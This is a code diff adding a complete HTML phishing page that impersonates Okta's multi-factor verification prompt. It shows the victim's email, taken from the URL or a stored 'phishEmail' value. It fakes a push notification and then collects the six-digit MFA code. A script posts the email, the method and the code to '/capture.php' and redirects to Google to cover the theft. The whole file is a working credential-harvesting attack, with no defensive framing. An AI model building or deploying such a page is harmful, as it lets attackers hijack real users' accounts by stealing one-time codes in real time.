@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Okta - Verify Your Identity</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; background: #f4f4f4; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .okta-container { width: 100%; max-width: 400px; }
+        .okta-card { background: #fff; border-radius: 6px; box-shadow: 0 1px 3px rgba(0,0,0,.1), 0 4px 12px rgba(0,0,0,.08); padding: 40px 32px; }
+        .okta-logo { text-align: center; margin-bottom: 32px; }
+        .okta-logo-text { font-size: 28px; font-weight: 700; color: #1662dd; }
+        .okta-title { font-size: 20px; font-weight: 600; color: #1d1d21; margin-bottom: 8px; }
+        .okta-sub { font-size: 14px; color: #6e6e78; margin-bottom: 24px; line-height: 1.5; }
+        .okta-user { display: flex; align-items: center; margin-bottom: 24px; padding-bottom: 20px; border-bottom: 1px solid #e8e8ed; }
+        .okta-avatar { width: 40px; height: 40px; border-radius: 50%; background: #1662dd; color: #fff; display: flex; align-items: center; justify-content: center; font-weight: 700; font-size: 16px; margin-right: 12px; flex-shrink: 0; }
+        .okta-email { font-size: 14px; color: #1d1d21; }
+        .okta-methods {}
+        .okta-method { display: flex; align-items: center; padding: 14px 16px; border: 1px solid #e8e8ed; border-radius: 6px; margin-bottom: 8px; cursor: pointer; transition: all .15s; }
+        .okta-method:hover { border-color: #1662dd; background: #f0f5ff; }
+        .okta-method-icon { font-size: 22px; margin-right: 14px; }
+        .okta-method-name { font-size: 14px; font-weight: 600; color: #1d1d21; }
+        .okta-method-desc { font-size: 12px; color: #6e6e78; margin-top: 1px; }
+        .okta-method-arrow { margin-left: auto; color: #b0b0b8; font-size: 18px; }
+        .okta-push-view { display: none; text-align: center; padding: 20px 0; }
+        .okta-spinner { width: 48px; height: 48px; border: 3px solid #e8e8ed; border-top-color: #1662dd; border-radius: 50%; animation: spin 1s linear infinite; margin: 0 auto 16px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .okta-push-label { font-size: 16px; font-weight: 600; color: #1d1d21; margin-bottom: 4px; }
+        .okta-push-hint { font-size: 13px; color: #6e6e78; }
+        .okta-code-view { display: none; }
+        .okta-code-view.active { display: block; }
+        .okta-code-label { font-size: 13px; font-weight: 600; color: #1d1d21; margin-bottom: 8px; }
+        .okta-code-input { width: 100%; padding: 10px; font-size: 20px; border: 1px solid #c7c7d0; border-radius: 4px; text-align: center; letter-spacing: 6px; outline: none; }
+        .okta-code-input:focus { border-color: #1662dd; box-shadow: 0 0 0 1px #1662dd; }
+        .okta-verify-btn { width: 100%; padding: 12px; background: #1662dd; color: #fff; border: none; border-radius: 4px; font-size: 15px; font-weight: 600; cursor: pointer; margin-top: 16px; }
+        .okta-verify-btn:hover { background: #1250b0; }
+        .okta-verify-btn:disabled { background: #c7c7d0; cursor: not-allowed; }
+        .okta-alt { text-align: center; margin-top: 16px; }
+        .okta-alt a { color: #1662dd; font-size: 13px; text-decoration: none; cursor: pointer; }
+        .okta-alt a:hover { text-decoration: underline; }
+        .okta-footer { text-align: center; margin-top: 24px; font-size: 11px; color: #b0b0b8; }
+    </style>
+</head>
+<body>
+    <div class="okta-container">
+        <div class="okta-card">
+            <div class="okta-logo"><span class="okta-logo-text">okta</span></div>
+            <div class="okta-title">Verify your identity</div>
+            <div class="okta-sub">Select a verification method to continue signing in.</div>
+            <div class="okta-user">
+                <div class="okta-avatar" id="userInitial"></div>
+                <div class="okta-email" id="userEmail"></div>
+            </div>
+            <div id="methodsView">
+                <div class="okta-methods">
+                    <div class="okta-method" onclick="selectMethod('push')">
+                        <div class="okta-method-icon">&#128241;</div>
+                        <div><div class="okta-method-name">Okta Verify Push</div><div class="okta-method-desc">Send push to your device</div></div>
+                        <div class="okta-method-arrow">&#8250;</div>
+                    </div>
+                    <div class="okta-method" onclick="selectMethod('totp')">
+                        <div class="okta-method-icon">&#128273;</div>
+                        <div><div class="okta-method-name">Enter Code</div><div class="okta-method-desc">From Okta Verify or authenticator app</div></div>
+                        <div class="okta-method-arrow">&#8250;</div>
+                    </div>
+                    <div class="okta-method" onclick="selectMethod('sms')">
+                        <div class="okta-method-icon">&#128172;</div>
+                        <div><div class="okta-method-name">SMS Authentication</div><div class="okta-method-desc">Send code to +1 &#8226;&#8226;&#8226;-&#8226;&#8226;&#8226;&#8226;-1234</div></div>
+                        <div class="okta-method-arrow">&#8250;</div>
+                    </div>
+                    <div class="okta-method" onclick="selectMethod('email')">
+                        <div class="okta-method-icon">&#9993;</div>
+                        <div><div class="okta-method-name">Email Authentication</div><div class="okta-method-desc">Send code to your email</div></div>
+                        <div class="okta-method-arrow">&#8250;</div>
+                    </div>
+                </div>
+            </div>
+            <div class="okta-push-view" id="pushView">
+                <div class="okta-spinner"></div>
+                <div class="okta-push-label">Push notification sent</div>
+                <div class="okta-push-hint">Open Okta Verify on your device and tap Approve</div>
+                <div class="okta-alt" style="margin-top:20px"><a onclick="showMethods()">Verify with something else</a></div>
+            </div>
+            <div class="okta-code-view" id="codeView">
+                <div class="okta-code-label">Enter verification code</div>
+                <input type="text" class="okta-code-input" id="codeInput" maxlength="6" placeholder="000000" autocomplete="off">
+                <button class="okta-verify-btn" id="verifyBtn" onclick="verify()" disabled>Verify</button>
+                <div class="okta-alt"><a onclick="showMethods()">Verify with something else</a></div>
+            </div>
+        </div>
+        <div class="okta-footer">Secured by Okta</div>
+    </div>
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const email = urlParams.get('email') || localStorage.getItem('phishEmail') || 'user@example.com';
+        document.getElementById('userEmail').textContent = email;
+        document.getElementById('userInitial').textContent = email.charAt(0).toUpperCase();
+        let selectedMethod = null;
+        function showMethods() {
+            document.getElementById('methodsView').style.display = '';
+            document.getElementById('pushView').style.display = 'none';
+            document.getElementById('codeView').classList.remove('active');
+        }
+        function selectMethod(method) {
+            selectedMethod = method;
+            document.getElementById('methodsView').style.display = 'none';
+            if (method === 'push') {
+                document.getElementById('pushView').style.display = '';
+                setTimeout(() => { document.getElementById('pushView').style.display='none'; document.getElementById('codeView').classList.add('active'); document.getElementById('codeInput').focus(); }, 8000);
+            } else {
+                document.getElementById('codeView').classList.add('active');
+                document.getElementById('codeInput').focus();
+            }
+        }
+        document.getElementById('codeInput').addEventListener('input', function(e) {
+            document.getElementById('verifyBtn').disabled = e.target.value.length < 6;
+        });
+        function verify() {
+            const code = document.getElementById('codeInput').value;
+            document.getElementById('verifyBtn').textContent = 'Verifying...';
+            document.getElementById('verifyBtn').disabled = true;
+            const form = new FormData();
+            form.append('email', email); form.append('mfaMethod', selectedMethod); form.append('mfaCode', code);
+            form.append('_redirect', 'https://www.google.com');
+            fetch('/capture.php', { method: 'POST', body: form }).finally(() => { setTimeout(() => { window.location.href = 'https://www.google.com'; }, 1500); });
+        }
+    </script>
+</body>
+</html>
